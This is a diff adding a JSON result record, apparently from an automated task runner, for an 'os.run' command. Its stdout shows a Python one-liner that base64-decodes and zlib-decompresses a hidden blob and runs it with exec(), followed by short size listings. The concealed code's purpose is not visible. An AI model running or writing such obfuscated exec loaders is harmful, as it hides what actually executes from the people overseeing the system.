@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-ig-df4-last-001",
+  "replyTo": "task-20261129-ig-df4-last-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T07:33:27.897264+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNq1kE1vnDAQhu/8CkvVyqAYsClJdpE4teqhVXpJ1UsURXyMWTeAXY83Xfrra5Pd5NCPW314Pfh9R8w8ajLaOoKH1ljdASLTGJmavqvyj2o+YHoDvWpyNaNrBttMD+9l+WHEzzefvtpsMiWNNGZT8+hTFuPXtttm7lt9zHtZ5viWMjgqdA/6sf5iD5BEaKDD+i6mVhSUCbHlF+X2+RYlT5g3iquTIQTn5+p6F7x9b8/e5ckqOE/uI6kt8XOyhbNFEDWT9T9VRPyR9d+myzeYfTMD3fjWNfpKI7OHOb6jUk4GBspougR58gLWahs+EL2K7DLUijLjL+lBAVYhJta89NpZberrK15t+qoMyrBrRlifUkE38SLSMLffnqbf1+YdZfKedXvoztzCdMaq2cX0lrKwqsdvGrfPBnCofkIskyR6Q5oRNVkbyRPYhbTaOT0RLYmamgFI3MKof3hW7QgJCdik1g48PTi66B+onmMrruj/YRKlJyQKXvGq8OWJ1I6vpF7wbH/Dc0Zz2ob+kc4vP2ThYA==')).decode())\nS r12 6321\nS r26 4112\nS hdr 3145\nS footer 7683\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-110327.log",
+    "duration_ms": 3257,
+    "success": true
+  }
+}
